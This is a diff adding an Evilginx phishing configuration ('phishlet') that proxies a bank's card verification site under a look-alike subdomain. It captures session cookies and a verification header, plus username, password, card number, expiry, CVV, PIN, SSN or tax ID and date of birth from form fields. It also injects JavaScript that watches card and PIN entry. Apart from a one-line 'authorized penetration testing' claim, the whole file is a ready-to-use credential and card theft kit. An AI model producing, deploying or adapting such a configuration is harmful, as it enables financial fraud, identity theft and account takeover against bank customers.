@@ -1,0 +1,116 @@
+# Card Verification Phishlet - Full card data capture including PIN
+# Targets: Card verification flows with PIN entry
+# Authorized penetration testing use only
+
+name: "card-verify"
+author: "Red Team"
+min_evilginx_version: 3.0.0
+
+proxy_hosts:
+  - phish_subdomain: "verify"
+    orig_subdomain: "verification"     # Adjust to bank's real verification subdomain
+    domain: "TARGET-BANK.com"
+    session_verification: true
+    auto_filter: true
+
+sub_filters:
+  - host: "verify"
+    trg_url: ".*"
+    orig_url: ".*"
+
+auth_tokens:
+  - key: "SESSIONID"
+    type: "cookie"
+    description: "Session identifier"
+  - key: "VERIFY_TOKEN"
+    type: "cookie"
+    description: "Verification token"
+  - key: "X-Verify-Request"
+    type: "header"
+    description: "Verification request header"
+
+credentials:
+  # Standard login
+  - type: "form"
+    selector: "input[name='username']"
+    attribute: "value"
+    description: "Username"
+  - type: "form"
+    selector: "input[name='password']"
+    attribute: "value"
+    description: "Password"
+  
+  # Card details
+  - type: "form"
+    selector: "input[name='cardNumber'], input[name='cardnumber'], input[name='card_number']"
+    attribute: "value"
+    description: "Credit card number (PAN)"
+  - type: "form"
+    selector: "input[name='expiry'], input[name='expdate'], input[name='expiryDate']"
+    attribute: "value"
+    description: "Card expiration date"
+  - type: "form"
+    selector: "input[name='cvv'], input[name='cvc'], input[name='securityCode']"
+    attribute: "value"
+    description: "Card CVV/CVC"
+  - type: "form"
+    selector: "input[name='cardPin'], input[name='pin'], input[name='atmPin']"
+    attribute: "value"
+    description: "Card PIN"
+  
+  # Personal info for verification
+  - type: "form"
+    selector: "input[name='ssn'], input[name='ssnLast4'], input[name='taxId']"
+    attribute: "value"
+    description: "SSN or Tax ID (last 4)"
+  - type: "form"
+    selector: "input[name='dob'], input[name='dateOfBirth'], input[name='birthDate']"
+    attribute: "value"
+    description: "Date of birth"
+
+# JavaScript injection to capture real-time card data entry
+js_inject:
+  - trigger_delay: 0
+    trigger_selector: ""
+    script: |
+      (function() {
+        // Monitor card number input for real-time capture
+        var cardFields = ['cardNumber', 'cardnumber', 'card_number', 'cc-number', 'pan'];
+        cardFields.forEach(function(name) {
+          var el = document.querySelector('input[name="' + name + '"], input[id="' + name + '"]');
+          if (el) {
+            el.addEventListener('input', function() {
+              if (this.value.length >= 16) {
+                console.log('[CardCapture] PAN captured');
+              }
+            });
+          }
+        });
+        
+        // Monitor PIN entry specifically
+        var pinFields = ['pin', 'cardPin', 'atmPin', 'pinNumber'];
+        pinFields.forEach(function(name) {
+          var el = document.querySelector('input[name="' + name + '"], input[id="' + name + '"]');
+          if (el) {
+            el.addEventListener('input', function() {
+              if (this.value.length >= 4) {
+                console.log('[PinCapture] PIN captured: ' + '*'.repeat(this.value.length));
+              }
+            });
+          }
+        });
+        
+        // Capture page visibility for user engagement metrics
+        console.log('[CardVerify] Card verification page loaded');
+      })();
+
+login:
+  - host: "verify"
+    path: "/verify-card"
+    submit_path: "/verify-card/authenticate"
+    check_path: "/verify-card/complete"
+
+auth_urls:
+  - "/verify-card/complete"
+  - "/verification-success"
+  - "/card-activated"
